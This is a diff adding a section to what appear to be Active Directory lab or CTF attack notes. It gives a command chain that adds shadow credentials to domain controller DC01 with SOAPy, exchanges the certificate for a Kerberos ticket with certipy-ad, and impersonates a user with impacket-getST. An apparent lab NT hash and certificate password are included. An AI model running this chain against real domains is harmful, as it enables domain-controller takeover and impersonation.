@@ -988,6 +988,42 @@ download 'C:\Users\ATHENA\Documents\NTDS\registry\SYSTEM'
 ```
 -------------------
 
+### RBCD over ADWS
+
+
+------------------
+
+- Generic write over computer `DC01`-:
+
+- Request shadow creds for computer-:
+
+```bash
+SOAPy millennium.corp/sully@10.1.122.209 -nt "7824282ac1df535de6726dac2b68556e" --shadow-target DC01$ --shadow-creds add
+```
+
+<img width="1648" height="503" alt="image" src="https://github.com/user-attachments/assets/4057960b-c7ea-4933-b1bb-3761307d6941" />
+
+- Exchange pfx cert to ccacche-:
+
+```bash
+certipy-ad auth -pfx Eo87DDde.pfx -dc-ip 10.1.122.209  -debug -password '5VtOAPp1Y2VYZAwFWlQa' -username 'DC01$' -domain 'millennium.corp'
+export KRB5CCNAME=dc01.ccache
+```
+
+<img width="1853" height="719" alt="image" src="https://github.com/user-attachments/assets/9bb5fbac-f324-438c-aee4-861c7147cb37" />
+
+- Request for service ticket using the computer's ticket on behalf of an spn-:
+
+```bash
+impacket-getST -dc-ip 10.1.122.209 -spn 'HTTP/DC01.millennium.corp' -impersonate athena -k  -k -no-pass 'MILLENNIUM.CORP/DC01$' -self -altservice HTTP/DC01.MILLENNIUM.CORP
+```
+
+<img width="1819" height="223" alt="image" src="https://github.com/user-attachments/assets/bf034ee6-6316-4624-b8f9-277ea2a444dc" />
+
+-----------
+
+
+
 
 
 
